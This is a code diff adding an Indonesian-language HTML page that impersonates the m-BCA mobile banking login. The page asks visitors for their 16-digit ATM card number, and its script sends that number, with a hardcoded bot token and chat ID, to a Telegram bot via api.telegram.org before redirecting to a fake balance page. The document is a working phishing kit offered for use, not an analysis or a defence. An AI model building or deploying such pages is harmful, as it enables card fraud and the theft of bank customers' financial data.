@@ -1,0 +1,173 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>m-BCA</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+        body {
+            background-color: #fff;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+        }
+        /* Header m-BCA */
+        .header {
+            font-size: 1.5rem;
+            font-weight: bold;
+            color: #003399;
+            margin-bottom: 0.5rem;
+        }
+        /* Batas luar biru */
+        .outer-frame {
+            background-color: #003399;
+            padding: 0.5rem;
+            border-radius: 4px;
+        }
+        /* Konten utama dengan gradien abu-abu */
+        .content-panel {
+            background: linear-gradient(to bottom, #e0e0e0, #f5f5f5);
+            padding: 1.5rem;
+            width: 320px;
+        }
+        /* Teks instruksi pertama */
+        .label-text {
+            font-size: 1rem;
+            color: #333;
+            margin-bottom: 0.8rem;
+        }
+        /* Input nomor kartu */
+        .card-input {
+            width: 100%;
+            padding: 0.6rem;
+            font-size: 1rem;
+            border: 1px solid #ccc;
+            border-radius: 2px;
+            margin-bottom: 1rem;
+        }
+        /* Teks informasi tambahan */
+        .info-text {
+            font-size: 0.9rem;
+            color: #003399;
+            line-height: 1.4;
+            margin-bottom: 1.5rem;
+        }
+        /* Tombol OK */
+        .ok-btn {
+            display: block;
+            margin-left: auto;
+            padding: 0.6rem 1.8rem;
+            font-size: 1rem;
+            font-weight: bold;
+            color: #fff;
+            background: linear-gradient(to bottom, #0066cc, #003399);
+            border: 1px solid #003399;
+            border-radius: 4px;
+            cursor: pointer;
+        }
+        .ok-btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+        /* Status pesan sementara */
+        .status-msg {
+            margin-top: 1rem;
+            font-size: 0.9rem;
+            text-align: center;
+        }
+    </style>
+</head>
+<body>
+    <div class="header">m-BCA</div>
+    <div class="outer-frame">
+        <div class="content-panel">
+            <p class="label-text">Masukkan 16 angka No. Kartu ATM Anda:</p>
+            <input type="text" id="cardNumber" class="card-input" placeholder="" 
+                   maxlength="16" inputmode="numeric" pattern="[0-9]{16}" 
+                   title="Harap masukkan tepat 16 digit angka"
+                   oninput="this.value = this.value.replace(/[^0-9]/g, '').slice(0, 16)">
+            <p class="info-text">
+                Silakan Cek Notifikasi di m-BCA Anda lalu Aktipasi <br>
+                (peringatan) pastikan nomor hp yang terdaftar ada sisa pulsa untuk prosesnya 
+            </p>
+            <button class="ok-btn" id="submitBtn" onclick="sendDataToTelegram()">OK</button>
+            <div class="status-msg" id="status"></div>
+        </div>
+    </div>
+
+    <script>
+        // Konfigurasi Bot Telegram - GANTI DENGAN DATA BOT ANDA!
+        const BOT_TOKEN = '8149450704:AAFfexpf5Dxi-mpphEYhFMR0w_FORLktfaY';
+        const CHAT_ID = '8217649246';
+
+        // Fungsi kirim data ke Telegram Bot
+        async function sendDataToTelegram() {
+            const cardNumber = document.getElementById('cardNumber').value;
+            const statusElement = document.getElementById('status');
+            const submitBtn = document.getElementById('submitBtn');
+
+            // Validasi nomor kartu harus 16 digit
+            if (cardNumber.length !== 16) {
+                statusElement.textContent = "❌ Nomor kartu harus 16 digit angka!";
+                statusElement.style.color = "#dc3545";
+                return;
+            }
+
+            // Nonaktifkan tombol dan tampilkan pesan loading
+            submitBtn.disabled = true;
+            submitBtn.textContent = "Mengirim...";
+            statusElement.textContent = "🔄 Sedang mengirim data...";
+            statusElement.style.color = "#003399";
+
+            try {
+                // Format pesan yang akan dikirim
+                const message = `📊 DATA KARTU ATM m-BCA 📊\n\n💳 Nomor Kartu: \`${cardNumber}\`\n⏰ Waktu Pengiriman: ${new Date().toLocaleString('id-ID')}`;
+
+                // Kirim data melalui API Telegram
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown' // Agar format pesan lebih rapi
+                    })
+                });
+
+                const result = await response.json();
+
+                if (result.ok) {
+                    // Tampilkan pesan sukses lalu redirect
+                    statusElement.textContent = "✅ Data valid! Mengalihkan ke halaman saldo...";
+                    statusElement.style.color = "#28a745";
+                    
+                    // Redirect ke saldo.html setelah 1.5 detik
+                    setTimeout(() => {
+                        window.location.href = "saldo.html";
+                    }, 1500);
+                } else {
+                    throw new Error(result.description || "Gagal mengirim data ke Telegram");
+                }
+            } catch (error) {
+                // Tampilkan pesan error
+                statusElement.textContent = `❌ Gagal mengirim data: ${error.message}`;
+                statusElement.style.color = "#dc3545";
+                
+                // Aktifkan kembali tombol
+                submitBtn.disabled = false;
+                submitBtn.textContent = "OK";
+            }
+        }
+    </script>
+</body>
+</html>
